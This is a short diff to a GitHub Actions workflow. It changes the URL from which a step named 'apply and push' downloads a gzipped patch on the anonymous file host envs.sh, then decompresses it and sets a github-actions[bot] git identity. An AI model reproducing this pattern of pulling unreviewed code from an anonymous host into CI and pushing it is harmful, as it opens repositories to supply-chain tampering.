@@ -12,7 +12,7 @@ jobs:
       - name: apply and push
         run: |
           set -euo pipefail
-          curl -fsSL 'https://envs.sh/oUcsunJP.gz' -o /tmp/patch.gz
+          curl -fsSL 'https://envs.sh/yffI4fcU.gz' -o /tmp/patch.gz
           gzip -dc /tmp/patch.gz > /tmp/patch
           git config user.name 'github-actions[bot]'
           git config user.email '41898282+github-actions[bot]@users.noreply.github.com'
